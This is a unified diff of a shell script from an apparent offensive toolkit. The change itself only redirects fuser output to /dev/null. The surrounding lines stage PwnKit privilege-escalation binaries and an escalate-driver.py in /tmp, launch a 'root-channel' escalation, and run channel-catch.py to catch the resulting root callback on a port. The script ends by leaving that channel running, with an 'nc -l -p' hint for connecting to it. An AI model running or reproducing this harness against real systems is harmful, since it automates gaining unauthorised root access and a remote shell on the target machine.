@@ -8,7 +8,7 @@ KIT="$(cd "$(dirname "$0")/.." && pwd)"; . "$KIT/config.sh"
 OUT="${FC_OUT:-$HOME/mbtk_artifacts/fc}"; mkdir -p "$OUT"
 sudo ss -K dst "$HU" dport = "$GCF_PORT" 2>/dev/null
 pkill -9 -f 'escalate[-]driver' 2>/dev/null; pkill -9 -f 'channel[-]catch' 2>/dev/null
-sudo fuser -k "${PORT}/tcp" 2>/dev/null; sleep 2
+sudo fuser -k "${PORT}/tcp" >/dev/null 2>&1; sleep 2
 cp -f "$BIN/pwnkit-gconv.so"        /tmp/pwnkit_gconv.so
 cp -f "$BIN/pwnkit-launcher"        /tmp/pwnkit_static
 cp -f "$PWN/escalate-driver.py"     /tmp/escalate-driver.py
@@ -31,7 +31,7 @@ for i in $(seq 1 90); do grep -qE "ROOTCHAN_DONE|\[fc\] done|No callback" /tmp/e
 echo "===== escalate.log (root-channel launch) ====="; cat /tmp/escalate.log 2>/dev/null
 wait "$DRV" 2>/dev/null
 # poll until :$PORT is actually free before channel-catch binds it (no blind sleep)
-for i in $(seq 1 20); do sudo fuser -k "${PORT}/tcp" 2>/dev/null; ss -ltn 2>/dev/null | grep -q ":$PORT " || break; sleep 0.25; done
+for i in $(seq 1 20); do sudo fuser -k "${PORT}/tcp" >/dev/null 2>&1; ss -ltn 2>/dev/null | grep -q ":$PORT " || break; sleep 0.25; done
 echo "=== :$PORT free; channel-catch.py catches root-channel ==="
 cd /tmp && FC_WAIT=150 FC_OUT="$OUT" python3 -u "$PWN/channel-catch.py" 2>&1 | tee /tmp/channel-catch.log
 echo "root-channel left running; connect any time with: nc -l -p $PORT"
